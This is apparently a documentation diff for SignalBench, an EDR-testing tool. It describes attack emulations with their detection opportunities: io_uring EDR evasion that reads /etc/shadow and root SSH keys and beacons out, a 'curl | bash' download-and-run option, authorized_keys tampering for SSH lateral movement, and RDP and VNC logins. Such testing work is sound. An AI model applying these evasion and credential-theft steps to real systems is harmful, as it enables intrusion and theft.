+- `/tmp/signalbench_t1620_<random>/` directory (removed at cleanup)
 
 Detection opportunities:
 - `memfd_create()` syscalls with an empty name argument
 - `fexecve()` from a process whose executable backing is `/memfd:...` rather than an on-disk path
 - Process-exec events where `/proc/[pid]/exe` resolves to `/memfd:<anything> (deleted)`
 - `gcc` invocations producing binaries under `/tmp` followed immediately by execution of those binaries
+- An outbound connection to port 80 from a process with no file on disk
 - Detection rules from Elastic, Falco and Sysdig all cover the `memfd_create` + `fexecve` pair natively
+
+### T1106-IOURING - io_uring Syscall-less Recon & C2 (RingReaper)
+
+Description:
+Recreates the io_uring EDR-evasion technique popularised by the RingReaper post-exploitation
+agent (Aug 2025). Drives real post-exploitation I/O ENTIRELY through io_uring
+submission/completion rings: reading sensitive files (/etc/passwd T1005; /etc/shadow plus
+the first /root/.ssh/id_* private key when root, T1003.008/T1552.004), enumerating active
+TCP connections (/proc/net/tcp, T1049) and logged-in users (utmp, T1033), statx-probing common
+SUID binaries for privesc recon, a chained Connect->Send->Recv C2 exchange plus a separate
+IORING_OP_WRITE second-channel beacon to the SignalBench sinkhole, and reading the stdout of
+benign recon commands (whoami / id / hostname / uname -a) back through the ring
+(IORING_OP_READ on the pipe fd). Prefers SQPOLL ring mode so the kernel polls the SQ on a
+dedicated thread (`iou-sqp-<pid>`) and userspace makes ZERO io_uring_enter syscalls for
+in-flight ops -- falls back to standard mode if SQPOLL setup is refused (CAP_SYS_NICE missing
+on kernels < 5.13). Because the work is driven by the ring rather than the
+openat/read/connect/recvfrom/statx/write syscalls, a sensor that only hooks syscalls sees
+none of it. This doubles as a coverage test: if the operator's XDR/EDR raises nothing, that is
+the io_uring blind spot being measured. Every host operation is read-only and the only egress
+targets the sinkhole; cleanup removes the session log directory. Requires a kernel >= 5.6
+with io_uring enabled (>= 5.13 for unprivileged SQPOLL).
+
+How it works:
+1. Builds an io_uring instance preferring SQPOLL (`IoUring::builder().setup_sqpoll(2000)`); on
+   EPERM (CAP_SYS_NICE missing) or any other setup error, transparently falls back to a
+   standard ring (`IoUring::new(32)`). The selected mode (`sqpoll` | `standard`) is recorded
+   in the session report.
+2. Submits OpenAt + Read + Close SQEs for the configured target file (default: /etc/passwd)
+   via the ring -- no openat / read / close syscalls.
+3. Submits OpenAt + Read SQEs for /proc/net/tcp to enumerate active TCP connections, with a
+   short post-pass that counts newline-delimited entries.
+4. Submits OpenAt + Read SQEs for /run/utmp (or /var/run/utmp as fallback) to read logged-in
+   users.
+5. When running as root: extends the read pass with /etc/shadow (T1003.008) and the first
+   id_* private key under /root/.ssh (T1552.004) -- via the same OpenAt+Read+Close helper, so
+   the mechanism is identical. Non-root invocations cleanly skip these with a reason.
+6. Submits Statx SQEs over a fixed set of common SUID binaries (/usr/bin/sudo, passwd, mount,
+   umount, su, chsh, chfn, newgrp, pkexec, /bin/ping) and flags any candidate whose st_mode
+   has the S_ISUID bit set; results logged for privesc-recon context.
+7. Spawns a small set of benign read-only recon commands (whoami, id, hostname, uname -a)
+   with stdout piped, then submits an IORING_OP_READ SQE for each child's pipe fd to read its
+   output back through the ring. The spawn itself uses fork+execve (the kernel has no
+   IORING_OP_EXEC), but every byte of command output crosses the io_uring channel rather than
+   a read(2) syscall -- mirroring the published RingReaper behaviour. Children are reaped
+   before each iteration returns.
+8. C2 exchange: a single linked chain (IOSQE_IO_LINK) of Connect -> Send -> Recv to the
+   SignalBench sinkhole on port 80, submitted in one submit_and_wait. Under SQPOLL this
+   produces zero io_uring_enter syscalls; under standard mode exactly one. Every operation of
+   the technique is linked to an IORING_OP_LINK_TIMEOUT of ten seconds, so a server that never
+   answers does not hold the run.
+9. Second-channel beacon via IORING_OP_WRITE on the same sinkhole socket fd, tagged with a
+   distinct URL path (/t1106-iouring-write). Exercises a different opcode so EDR rules that
+   only key on Send/Recv have a separate IoC to fail.
+10. Closes the socket via OP_CLOSE (with libc::close fallback) and writes a session log under
+    /tmp/signalbench_t1106_<random>/ summarising every step's outcome and the selected ring
+    mode. Cleanup removes the directory.
+
+Commands executed:
+```
+io_uring_setup(ring_size, params, IORING_SETUP_SQPOLL?)   [only syscall for ring creation]
+-- all subsequent I/O via the ring (standard: one io_uring_enter per submit_and_wait,
+   SQPOLL: zero io_uring_enter for in-flight ops) --
+openat   /etc/passwd                [OpenAt SQE]
+read     /etc/passwd                [Read SQE]
+close    /etc/passwd                [Close SQE]
+openat   /proc/net/tcp              [OpenAt + Read + Close SQEs]
+openat   /run/utmp                  [OpenAt + Read + Close SQEs]
+openat   /etc/shadow                [root only: OpenAt + Read + Close SQEs]
+openat   /root/.ssh/id_*            [root only: first private key found]
+statx    {sudo,passwd,mount,...}    [Statx SQEs, no statx syscalls]
+read     <whoami stdout pipe>       [Read SQE on child pipe fd]
+read     <id stdout pipe>           [Read SQE on child pipe fd]
+read     <hostname stdout pipe>     [Read SQE on child pipe fd]
+read     <uname -a stdout pipe>     [Read SQE on child pipe fd]
+connect+send+recv  <sinkhole>:80    [ONE linked chain (IOSQE_IO_LINK), one submit]
+write              <sinkhole>:80    [OP_WRITE second-channel beacon, distinct URL]
+close              <sinkhole>:80    [Close SQE on sinkhole fd]
+```
+
+Parameters:
+- `target_file`: Sensitive file read via io_uring OpenAt+Read. Read-only. Default: /etc/passwd
+
+Detection opportunities:
+- io_uring_setup() at process start with IORING_SETUP_SQPOLL is a strong IoC by itself; the
+  SQPOLL ring spawns a kernel thread visible as `iou-sqp-<pid>` in `ps -ef` / `top`.
+- io_uring_enter() syscalls: zero under SQPOLL, a small bounded count (typically <= 5) under
+  standard mode for the same technique -- much lower than a naive port would produce.
+- Processes holding anonymous [io_uring] inode fds in /proc/[pid]/fd.
+- A conspicuous ABSENCE of openat/read/connect/recvfrom/statx/write syscalls for activity
+  that demonstrably touched files and the network -- the tell-tale gap for syscall-audit
+  sensors.
+- Coverage of the IORING_OP_WRITE opcode in addition to Send/Recv -- an early-gen
+  io_uring-rule gap exercised by the second-channel beacon.
+- eBPF/KRSI-LSM, Falco, and Tetragon io_uring rules that instrument the ring submission path
+  (e.g. `io_uring_submit_sqe`) rather than individual syscalls.
+- IMPORTANT: classic syscall hooking and seccomp-based auditing will NOT see this technique;
+  if the sensor raises nothing, that is the io_uring coverage gap being measured.
+- Hardened hosts can neutralise io_uring entirely via sysctl kernel.io_uring_disabled=2.
+
+**References:**
+- AhnLab Security Emergency Response Center (ASEC), August 2025 -- original RingReaper
+  post-exploitation agent reporting and io_uring opcode analysis
 
 ## EXECUTION Techniques
 
@@ -951,13 +1026,14 @@ How it works:
    - Command substitution
 3. Creates and executes scripts with suspicious behaviours
 4. Logs all command executions and their outputs
+5. Reports how many of its steps ran. `use_obfuscation=true` quotes `curl | bash`, the downloaded script, Python and Perl in such a way that the shell finds no such command (exit 127 or a syntax error): only their command lines appear, and the result is `PARTIAL`, or `FAILED` when no step ran. Use `use_obfuscation=false` to run them: `curl | bash` then executes whatever `download_url` serves
 
 Parameters:
-- `interpreter`: Type of interpreter to use (bash, python, perl)
-- `obfuscation`: Obfuscation technique to apply (base64, hex, variable, none)
-- `command`: Command to execute (if not specified, uses reconnaissance commands)
+- `payload_type`: Type of payload to execute (bash, python, perl, encoded) (default: `bash`)
+- `download_url`: URL to download and execute payloads from (default: `https://raw.githubusercontent.com/simonsigre/gocortex/refs/heads/main/test-script.sh`). With `payload_type=python`, `test-script.py` in the same directory is downloaded instead
 - `output_dir`: Directory to save execution artefacts
 - `log_file`: Path to save execution logs
+- `use_obfuscation`: Whether to use command obfuscation techniques (default: `true`)
 
 Artefacts:
 - Temporary script files (cleaned up automatically after execution)
@@ -971,79 +1047,67 @@ Detection opportunities:
 - Use of eval or other execution functions in scripts
 - Multiple command interpreter or encoding techniques in sequence
 
-### T1059 - Possible C2 via dnscat2
-
-Description:  
-Downloads and executes a test file named dnscat2 to simulate command and control communications over DNS.
-
-How it works:
-1. Uses curl or wget to download a file from the Palo Alto Networks API
-2. The downloaded file is a test file designed to look like dnscat2, a known C2 tool
-3. The file is executed with basic C2 parameters to simulate a command and control session
-4. This test intentionally triggers EDR/AV alerts as it uses a real-world C2 simulation file
-
-Parameters:
-- `download_url`: URL to download the file from (default uses a Palo Alto Networks test file)
-- `output_file`: Path to save the downloaded file
-- `log_file`: Path to save execution logs
-- `c2_domain`: Domain to use for simulated C2 communications
-
-Artefacts:
-- Downloaded dnscat2 executable (cleaned up automatically after execution)
-- C2 execution log file (cleaned up automatically after execution)
-
-Detection opportunities:
-- Download of known malicious or suspicious filenames
-- Execution of tools known to be used for C2 communications
-- DNS traffic patterns consistent with command and control channels
-- Creation and execution of files with signatures matching known C2 tools
-
 ### T1059.004 - Unix Shell Execution
 
-Description:  
-Executes suspicious commands via Unix shell.
+Description:
+Bounded Unix shell execution of fixed benign scripts, a real parent/child
+shell chain, and decoding a fixed marker. No reverse shell, download,
+injection or arbitrary command input. Registered through the validation adapter (`src/techniques/validation/mod.rs`), which replaces the legacy implementation; it is not run.
 
 How it works:
-1. Executes a specified command through a shell
-2. Creates a log file documenting the command execution
-3. Captures standard output and error from the command
+1. Creates a new private session directory under `workspace_parent`, `signalbench-lab-<run id>/` (mode 0700; `owner.json`, `evidence.json` and `data/`)
+2. Writes `data/marker.sh` (`#!/bin/sh`, `set -euC`, then writes
+   `signalbench synthetic marker` to `shell-marker.txt`) and
+   `data/encoded.txt` (`SIGNALBENCH_SYNTHETIC` in base64)
+3. Runs, each from `data/`, with stdin, stdout and stderr discarded, an environment of `PATH` and `LC_ALL=C` alone, in its own process group and bounded to 5 seconds (the whole run to 30): `/bin/sh marker.sh` (`script_execution`);
+   `/bin/sh -c "set -euC; /bin/sh -c 'printf signalbench > child-marker.txt'; test -s child-marker.txt; : chain_complete"`
+   (`parent_child_chain`: signalbench -> sh -> sh); and
+   `base64 --decode encoded.txt` (`fixed_marker_decode`)
 
 Parameters:
-- `shell`: Shell to use for command execution
-- `command`: Command to execute
-- `log_file`: Path to save execution log
+- `workspace_parent` (default `/tmp`): an existing absolute lab directory, under which the new session directory is made. No symlink, `.` or `..` components; `/`, `/etc`, `/usr`, `/bin`, `/sbin`, `/lib`, `/lib64`, `/boot`, `/proc`, `/sys`, `/dev`, `/run` and the safety module's protected paths are refused
+
+Any other parameter (the old `shell`, `command` and `log_file` among them; Voltron's three transport fields aside) is refused before anything runs, dry run included: `T1059.004 no longer accepts '<name>'; use workspace_parent ...`.
 
 Artefacts:
-- Command execution log file (cleaned up automatically after execution)
-- Any output file created by the executed command
+- The session directory: cleanup removes `data/` and keeps `owner.json` and `evidence.json` for correlation (`--no-cleanup` keeps `data/` too)
 
 Detection opportunities:
-- Execution of unusual or suspicious shell commands
-- Shell commands that create files in temporary directories
+- A signalbench -> `/bin/sh` -> `/bin/sh` process chain, and `base64
+  --decode` as a child of signalbench
+- Files created by a shell in a `signalbench-lab-*/data` directory
+- `evidence.json` records each phase's operation, status, child PID and exit code -- operations, not sensor receipt or alert generation ([CORTEX-LINUX-VALIDATION.md](CORTEX-LINUX-VALIDATION.md))
 
 ### T1059.006 - Python Script Execution
 
-Description:  
-Executes a potentially malicious Python script.
+Description:
+Isolated Python execution with a bounded loopback marker exchange,
+self-only file-descriptor enumeration and a synthetic report. No
+other-process environment reads or live credentials. Registered through the validation adapter (`src/techniques/validation/mod.rs`), which replaces the legacy implementation; it is not run.
 
 How it works:
-1. Creates a Python script file with simulated malicious content
-2. Script includes various suspicious behaviours like system reconnaissance, file operations
-3. Invokes the script via `/bin/sh -c "python3 <script>"` so the process tree is signalbench -> sh -> python3. Real attackers invariably invoke Python through a shell; behavioural rules calibrated on Linux endpoints expect that lineage.
+1. Creates a new private session directory under `workspace_parent`, `signalbench-lab-<run id>/` (mode 0700; `owner.json`, `evidence.json` and `data/`)
+2. Writes `data/worker.py`, a fixed worker
+   (`src/techniques/validation/python_worker.py`)
+3. Runs `python3 -I -S worker.py` directly (no shell), each from `data/`, with stdin, stdout and stderr discarded, an environment of `PATH` and `LC_ALL=C` alone, in its own process group and bounded to 5 seconds (the whole run to 30). The worker
+   listens on 127.0.0.1 on an ephemeral port, connects to itself, sends
+   `SIGNALBENCH_SYNTHETIC` and reads `OK` back (2-second timeouts), counts
+   its own `/proc/self/fd` entries and writes `python-marker.txt` with the
+   result (`python_fixture_worker`)
 
 Parameters:
-- `script_file`: Path to create and save the Python script
-- `log_file`: Path to save execution log
+- `workspace_parent` (default `/tmp`): an existing absolute lab directory, under which the new session directory is made. No symlink, `.` or `..` components; `/`, `/etc`, `/usr`, `/bin`, `/sbin`, `/lib`, `/lib64`, `/boot`, `/proc`, `/sys`, `/dev`, `/run` and the safety module's protected paths are refused
+
+Any other parameter (the old `script_file` and `log_file` among them; Voltron's three transport fields aside) is refused before anything runs, dry run included: `T1059.006 no longer accepts '<name>'; use workspace_parent ...`.
 
 Artefacts:
-- Python script file (cleaned up automatically after execution)
-- Script execution log file (cleaned up automatically after execution)
-- Script output file (cleaned up automatically after execution)
+- The session directory: cleanup removes `data/` and keeps `owner.json` and `evidence.json` for correlation (`--no-cleanup` keeps `data/` too)
 
 Detection opportunities:
-- Creation and execution of Python scripts with suspicious content
-- Scripts that collect system information or simulate data exfiltration
-- A `/bin/sh -c` parent spawning `python3` running a script from `/tmp`
+- `python3 -I -S worker.py` as a child of signalbench, its working directory
+  a `signalbench-lab-*/data` directory
+- A loopback TCP connection from the process to itself
+- `evidence.json` records each phase's operation, status, child PID and exit code -- operations, not sensor receipt or alert generation ([CORTEX-LINUX-VALIDATION.md](CORTEX-LINUX-VALIDATION.md))
 
 ### T1059.004.001 - Uncommon Remote Shell Commands
 
@@ -1062,7 +1126,7 @@ Parameters:
 - `log_file`: Path to save command execution log (default: /tmp/signalbench_uncommon_cmds)
 
 Artefacts:
-- Uncommon command scripts (e.g., /tmp/signalbench_backdoor, /tmp/signalbench_rootkit) (cleaned up automatically)
+- Uncommon command scripts (e.g. signalbench_backdoor, signalbench_rootkit) in `/tmp/signalbench_uncommon_commands_<random>/` (cleaned up automatically)
 - Command execution log file (cleaned up automatically after execution)
 
 Detection opportunities:
@@ -1078,97 +1142,151 @@ Detection opportunities:
 ### T1021.004 - SSH Lateral Movement
 
 Description:  
-Executes REAL SSH lateral movement attempts using sshpass and ssh commands.
+Logs in to this host's own SSH server (127.0.0.1:22; under Voltron the attacker's) with a key it has just added to the user's own `authorized_keys`, as an attacker with a foothold does. Nothing but 127.0.0.1 is contacted: the sinkhole has no SSH service. If no login works, the run is `FAILED`.
 
 How it works:
-1. Attempts SSH connections to specified target hosts
-2. Uses key-based authentication to avoid password prompts
-3. Creates a log file documenting connection attempts and results
+1. Generates an RSA key pair in `/tmp/signalbench_ssh_lateral_<random>/` (0700)
+2. Backs up `~/.ssh/authorized_keys` beside itself and appends the public key. Refused when the home directory, `~/.ssh` or the file is not the user's own
+3. Runs commands over SSH to 127.0.0.1 with that key, then a port forward (`-L`) and a dynamic tunnel (`-D`)
+4. Cleanup puts `authorized_keys`, its mode and that of `~/.ssh` back and checks that the key is gone; so does an error on the way
 
 Parameters:
-- `targets`: Comma-separated list of IPs or hostnames to target
-- `username`: Username to use for SSH connections
+- `commands`: Comma-separated commands to run over SSH (default: `whoami,uname -a,hostname,id,env`)
 - `log_file`: Path to save the log file
 
 Artefacts:
-- SSH connection log file (cleaned up automatically after execution)
+- Key pair, SSH log file, `authorized_keys` backup (cleaned up automatically after execution)
 
 Detection opportunities:
 - Multiple SSH connection attempts in rapid succession
 - SSH connections to unusual or varied destinations
+
+### T1021.001 - RDP Lateral Movement
+
+**MITRE ATT&CK:** [T1021.001 - Remote Services: Remote Desktop Protocol](https://attack.mitre.org/techniques/T1021/001/)
+
+Description:  
+A real RDP Network Level Authentication (NLA) login attempt, made as xfreerdp 2.x on Linux makes it, against the sinkhole's RDP service (`rdp.signalbench.sigre.xyz:3389`, which answers as a Windows Server 2016 member server and always refuses the login).
+
+How it works:
+1. Connects to `target_host:target_port` (default `rdp.signalbench.sigre.xyz:3389`), resolved through the system resolver with no fallback address
+2. Sends the X.224 Connection Request in cleartext: TPKT, X.224 CR, the routing cookie `Cookie: mstshash=<username>` and an RDP_NEG_REQ asking for PROTOCOL_SSL | PROTOCOL_HYBRID (TLS and CredSSP)
+3. Reads the Connection Confirm; the sinkhole's RDP_NEG_RSP selects PROTOCOL_HYBRID (an RDP_NEG_FAILURE, or a server offering standard RDP security only, ends the run)
+4. Completes TLS, accepting the self-signed certificate as mstsc's "connect anyway" does (handshake signatures are still verified) and logging its SHA-256 fingerprint
+5. CredSSP (TSRequest version 6): sends an NTLM NEGOTIATE, reads the server's CHALLENGE and logs its NetBIOS and DNS names (as nmap's rdp-ntlm-info reports them), then sends an NTLMv2-shaped AUTHENTICATE as `<domain>\<username>` from workstation `SIGNALBENCH` with pubKeyAuth and clientNonce
+6. Reads the refusal (TSRequest errorCode STATUS_LOGON_FAILURE, 0xC000006D), closes TLS and logs every step
+
+The NTLM proofs (NTProofStr, MIC, session key) and pubKeyAuth are random bytes: no password is ever derived, so the attempt cannot log in anywhere, even at a real server named through `--config`, and no TSCredentials are ever sent. Every read is bounded (5 s each, 20 s for the exchange; a TPKT 4 KiB, a TSRequest 16 KiB). The AUTHENTICATE's flags are built as winpr builds them (0xE288A235 against the sinkhole: SEAL, no target-type bit), not echoed from the CHALLENGE. It has no peer half, as a Linux victim has no NLA service to answer: in Voltron mode the attacker aims at the sinkhole (or `target_host`), and a dispatch that names a victim is refused. Dry run sends and resolves nothing. The log is created new: an existing file at `log_file` is refused, never overwritten.
+
+Parameters:
+- `target_host`: RDP server (default: `rdp.signalbench.sigre.xyz`)
+- `target_port`: RDP port (default: 3389)
+- `username`: Lab user for the mstshash cookie and the AUTHENTICATE (default: `sb-lab-user`)
+- `domain`: Lab domain for the AUTHENTICATE (default: `SIGNALBENCH-LAB`)
+- `log_file`: Path to save the exchange log (default: `/tmp/signalbench_t1021_001_rdp.log`)
+
+Artefacts:
+- RDP exchange log, owner-only (cleaned up automatically). A `log_file` you name is refused if anything is already there. With none, a log an earlier run kept (`--no-cleanup`, `cleanup_after: false`) is left alone and the run logs to a new file beside it (`<default name>.<8 hex>.log`), listed in the run's artifacts.
+
+Detection opportunities:
+- Outbound TCP 3389 to an internet host from a Linux server
+- Cleartext X.224 Connection Request carrying `Cookie: mstshash=sb-lab-user` and requestedProtocols 0x3
+- TLS on 3389 straight after the X.224 Connection Confirm
+- On a real target: an NLA logon failure (Windows event 4625, logon type 3, NTLM)
 
 ### T1021.005 - VNC Lateral Movement
 
 **MITRE ATT&CK:** [T1021.005 - Remote Services: VNC](https://attack.mitre.org/techniques/T1021/005/)
 
 Description:  
-Simulates VNC-based lateral movement by attempting a VNC connection to the target host's display server. Invokes `vncviewer -viewonly` with a 5-second timeout to generate RFB protocol connection attempts, port 5900 traffic, and connection log entries typical of VNC lateral movement reconnaissance.
+Standalone, a real RFB VNC viewer session against the sinkhole's VNC service (`sinkhole.signalbench.sigre.xyz:5900`, which accepts any VNC Authentication response), then `vncviewer` started through bash at the same server. In Voltron mode the victim serves the attacker the same session, peer to peer, and the hive gives a verdict. (Up to v1.8.7 the standalone run started `vncviewer -viewonly 127.0.0.1:0` and probed 127.0.0.1:5900.)
 
-How it works:
-1. Determines role from Voltron context (`__voltron_role`): attacker initiates the connection, victim acts as target
-2. As attacker: invokes `vncviewer -viewonly <target>:<display>` via bash with a 5-second timeout
-3. Records connection attempt, exit code, and stdout/stderr to log file
-4. As victim: logs target role and documents the listening port
+How it works (standalone, or a Voltron attacker with no victim named):
+1. Connects to `target_host` on `vnc_port` (or 5900 + `display`), default `sinkhole.signalbench.sigre.xyz:5900`, resolved through the system resolver with no fallback address
+2. Answers the server's ProtocolVersion with its own, at most `RFB 003.008` (RFC 6143 7.1.1: 3.8 to a 3.8 or later server, 3.7 to 3.7, 3.3 to 3.3-3.6), chooses security type 2 (VNC Authentication; in 3.3 the server chooses) and answers the 16-byte challenge with its DES encryption under `vnc_password`
+3. Reads SecurityResult (3.7 and 3.3 send none after security type None), sends ClientInit (shared) and reads ServerInit (the sinkhole: 1024x768, 24 bpp, "SignalBench VNC Server"; a pixel format outside RFC 6143's 8, 16 or 32 bits is refused, except the sinkhole's 24, which is read and noted)
+4. Sends SetEncodings (Raw, CopyRect, DesktopSize), a full-screen FramebufferUpdateRequest, a PointerEvent and an incremental request, reading and discarding each framebuffer update; every read is bounded (5 s each, 30 s the session, 8 MiB an update)
+5. Starts `bash -c "timeout 5 vncviewer -viewonly <target_host>::<port> || true"` (every argument quoted; a `target_host` that is not a host name or address is refused), whatever the session did, and logs its first stderr line. The `|| true` keeps bash as timeout's parent: bash execs a lone command in its own place
+6. Logs every step and the result; a refusal, failed login or silent server is reported as a failed run with the step named
+
+How it works (Voltron, with a victim):
+1. **Victim** (dispatched first): logs its VNC processes and its listeners on 5900-5909, then listens on `vnc_port` (or 5900 + `display`) of its own address on the hive's network, serves one RFB 3.8 session to the attacker's IP alone (any other connection is closed unread and recorded) and reports what it read
+2. **Attacker** (dispatched when the victim listens): connects, waits for the victim's device to confirm that connection (at most 10 seconds; without it nothing is sent), and holds the session of steps 2-4 above with the victim, both ends using `vnc_password`. It starts no `vncviewer`, unlike standalone: that would open a connection of its own, which nobody confirms, and a port the victim forwards would take it to another host
+3. The hive says FLOW PROVEN when both ends report the same connection and the victim read every message the attacker sent to the end of the session, else NOT PROVEN with the reason
 
 Parameters:
-- `vnc_port`: VNC port to connect to (default: 5900)
+- `target_host`: VNC server of the standalone run (default: `sinkhole.signalbench.sigre.xyz`)
+- `vnc_port`: VNC port to connect to (default: 5900 + `display`)
 - `display`: X display number, added to base port 5900 (default: 0)
+- `vnc_password`: Lab password for VNC Authentication (default: `signalbench`)
 - `log_file`: Path to save connection log (default: `/tmp/signalbench_vnc_lateral_movement.log`)
 
 Artefacts:
-- VNC connection attempt log (cleaned up automatically)
+- VNC session log, owner-only (cleaned up automatically). A `log_file` you name is refused if anything is already there. With none, a log an earlier run kept (`--no-cleanup`, `cleanup_after: false`) is left alone and the run logs to a new file beside it (`<default name>.<8 hex>.log`), listed in the run's artifacts.
 
 Detection opportunities:
-- VNC connection attempts on ports 5900-5909
-- RFB protocol handshake patterns
+- VNC connection attempts on ports 5900-5909, here to an internet host
+- Cleartext RFB handshakes: `RFB 003.008` banners, security type 2, the 16-byte challenge and response
+- FramebufferUpdateRequests and framebuffer data flowing back to the client
 - `vncviewer` process spawned from a non-display-session parent
-- Network connections to uncommon VNC ports from server-class processes
-- EDR process telemetry: signalbench -> bash -> vncviewer lineage
+- EDR process telemetry: signalbench -> bash -> timeout -> vncviewer lineage (standalone, and a Voltron attacker with no victim named)
 
 ### T1021.004-PROTO - SSH Protocol Lateral Movement
 
 **MITRE ATT&CK:** [T1021.004 - Remote Services: SSH](https://attack.mitre.org/techniques/T1021/004/)  
-**Voltron Mode required** - use `signalbench voltron run --technique T1021.004-PROTO --attacker <host> --victim <host>`
+**Target:** the sinkhole by default (`signalbench run T1021.004-PROTO`, or `signalbench voltron run --technique T1021.004-PROTO --attacker <host>`); a peer when you name one (`signalbench voltron run --technique T1021.004-PROTO --attacker <host> --victim <host>`). Not in `list`, `category` or `ALL_CAPS`; `voltron list` shows it.
 
 Description:  
-Implements the SSH protocol per RFC 4253 without relying on the system SSH binary to generate authentic SSH lateral movement telemetry. The victim host runs an SSH server on port 2222 (avoiding the system SSH on port 22). The server handles version exchange, key exchange (KEX) negotiation, and authentication. The attacker connects as an SSH client, completes the full protocol handshake, and simulates a 30-second active SSH session with channel requests and command execution. All traffic is cleartext SSH protocol (no encryption) for maximum security product visibility.
+An SSH-like exchange between two Voltron peers on port 2222 (avoiding the system SSH on port 22), peer to peer. It opens as SSH does, with both version lines, and is not SSH after them: there is no key exchange, no authentication, no encryption, no channel, and no command is run. It shows whether a sensor or a firewall between the two hosts sees SSH banners on a non-standard port, and cleartext that is not SSH behind them.
 
-How it works:
-1. **Victim**: Binds to port 2222, sends `SSH-2.0-OpenSSH_8.9p1` banner, processes KEX INIT, responds with NEWKEYS, accepts auth request for user `signalbench`, opens session channel, holds open for 30 seconds
-2. **Attacker**: Connects to victim port 2222, completes version exchange and KEX INIT, authenticates, opens session channel, sends channel exec request (`id; uname -a; cat /etc/passwd`), reads any response data, holds channel open for 30 seconds
+With no victim named, the attacker tries `sinkhole.signalbench.sigre.xyz:2222`, resolved through the system resolver with no fallback address. The sinkhole has no service for this exchange today, so the run fails and says that nothing answered. Port 22 is never tried: there the sinkhole's host runs its own SSH.
+
+How it works (Voltron, with a victim):
+1. **Victim** (dispatched first, told the attacker's address): listens on port 2222 of its own address on the hive's network, never on every address, for at most 120 seconds. One connection, from the attacker's IP alone, is served; any other is closed unread and recorded
+2. **Attacker** (dispatched when the victim says it listens): connects to it, and sends nothing until the victim's device has confirmed that connection (at most 10 seconds)
+3. Both send their version line: `SSH-2.0-SignalBench_SSH_1.0` (victim), `SSH-2.0-SignalBench_Client_1.0` (attacker)
+4. Both send 256 zero bytes, where the key exchange would be
+5. The attacker sends the line `password authentication`; the victim answers `Authentication successful` (nothing is checked)
+6. For 45 seconds the attacker sends a command name every two seconds (`whoami`, `uname -a`, `id`, `pwd`, `env`); the victim answers each with `Shell output data`
+7. Each end checks every byte it reads against what the other sends, with bounded reads, and reports; the hive says FLOW PROVEN only when both ends report the same connection, the victim read every message the attacker sent and the session came to its end, else NOT PROVEN with the reason
 
 Parameters:
-- `log_file`: Path to save SSH protocol log (default: `/tmp/signalbench_ssh_proto.log`)
+- `log_file`: Path to save the log of the exchange (default: `/tmp/signalbench_ssh_proto.log`)
 
 Artefacts:
-- SSH protocol session log (cleaned up automatically)
+- Log of the exchange, mode 0600, never written over an existing file (a kept one gets a new file beside it); cleaned up automatically, also after a run that fails or is interrupted
 
 Detection opportunities:
-- SSH connections on non-standard port 2222
-- SSH-2.0 protocol banners on unexpected ports
-- KEX INIT packets and NEWKEYS exchanges outside system SSH daemon
-- Session channel open and command exec request messages
-- Sustained SSH-shaped traffic over 30+ seconds from a non-SSH parent process
-- SignalBench SSH version string in protocol banner
+- SSH-2.0 version lines on non-standard port 2222, with SignalBench's names in them
+- A connection that opens with SSH version lines and goes on in cleartext, with no key exchange (no KEXINIT)
+- Command names and their output in cleartext
+- A 45-second session from a process that is not an SSH client or server
 
 ### T1021.005-PROTO - VNC Protocol Lateral Movement
 
 **MITRE ATT&CK:** [T1021.005 - Remote Services: VNC](https://attack.mitre.org/techniques/T1021/005/)  
-**Voltron Mode required** - use `signalbench voltron run --technique T1021.005-PROTO --attacker <host> --victim <host>`
+**Target:** the sinkhole by default (`signalbench run T1021.005-PROTO`, or `signalbench voltron run --technique T1021.005-PROTO --attacker <host>`); a peer when you name one (`signalbench voltron run --technique T1021.005-PROTO --attacker <host> --victim <host>`). Not in `list`, `category` or `ALL_CAPS`; `voltron list` shows it.
 
 Description:  
-Implements the RFB (Remote Framebuffer) protocol per RFC 6143 plus the TightVNC file transfer extension (messages 132-133) to generate authentic VNC lateral movement telemetry with data exfiltration. The victim runs an RFB server on port 5900, handling the full protocol handshake including ProtocolVersion negotiation, VNC Authentication with DES-encrypted challenge/response, and ServerInit. The attacker connects as an RFB client, completes authentication, and simulates a 45-second active VNC session with FramebufferUpdateRequests, PointerEvents, and TightVNC file uploads. All traffic is cleartext (no TLS) for maximum security product visibility.
+RFB (the Remote Framebuffer protocol, RFC 6143) between two Voltron peers, peer to peer, with file uploads in TightVNC's messages 132 and 133. Both ends are SignalBench's own code: no VNC server or viewer is needed. All traffic is cleartext (no TLS).
 
-How it works:
-1. **Victim**: Binds to port 5900, sends `RFB 003.008` banner, executes VNC Authentication challenge (8-byte random nonce, DES-encrypted by attacker), sends ServerInit with display dimensions, accepts incoming client messages for 45 seconds
-2. **Attacker**: Connects, completes ProtocolVersion + VNC Auth handshake, sends FramebufferUpdateRequest, sends PointerEvent sequences, then initiates TightVNC file transfer - FileListRequest (msg 132) then FileUploadRequest (msg 133) uploading `gocortex.sh` (8 KB) and `ssigre-malware.bin` (24 KB ELF binary)
+With no victim named, the attacker holds steps 3-5 with the sinkhole's VNC service, `sinkhole.signalbench.sigre.xyz:5900` (system resolver, no fallback address): the same 45-second session with both uploads, but at most 60 update requests, as the sinkhole answers 64 a session. The sinkhole accepts any VNC Authentication response, logs the uploads and acknowledges none, so the result says what was sent, not what was received.
+
+How it works (Voltron, with a victim):
+1. **Victim** (dispatched first, told the attacker's address): listens on port 5900 of its own address on the hive's network, never on every address, for at most 120 seconds. One connection, from the attacker's IP alone, is served; any other is closed unread and recorded
+2. **Attacker** (dispatched when the victim says it listens): connects to it
+3. `RFB 003.008` both ways, security type 2 (VNC Authentication): a random 16-byte challenge, answered with its DES encryption under `vnc_password`; a wrong response is refused. ClientInit, then ServerInit (1024x768, 32 bits a pixel, "SignalBench VNC Server")
+4. For 45 seconds the attacker sends a FramebufferUpdateRequest, reads the victim's 100x100 raw update whole and sends a PointerEvent, twice a second
+5. At 10 seconds it uploads `gocortex.sh` (8 KB, a script that is never run) and at 20 seconds `ssigre-malware.bin` (24 KB: an ELF header and random bytes), each an Upload Request (132) and Upload Data messages (133) of 8 KB
+6. The victim reads each message as its type is framed, counts and hashes the uploads and never writes them to disk; anything it does not expect ends the session with the reason
+7. The hive says FLOW PROVEN only when both ends report the same connection, the victim read every message the attacker sent, the session came to its end and both files arrived whole (names, sizes and SHA-256 as sent), else NOT PROVEN with the reason
 
 Parameters:
 - `vnc_password`: VNC password for DES authentication, max 8 characters (default: `signalbench`)
 - `log_file`: Path to save RFB protocol log (default: `/tmp/signalbench_vnc_proto.log`)
 
 Artefacts:
-- RFB protocol session log (cleaned up automatically)
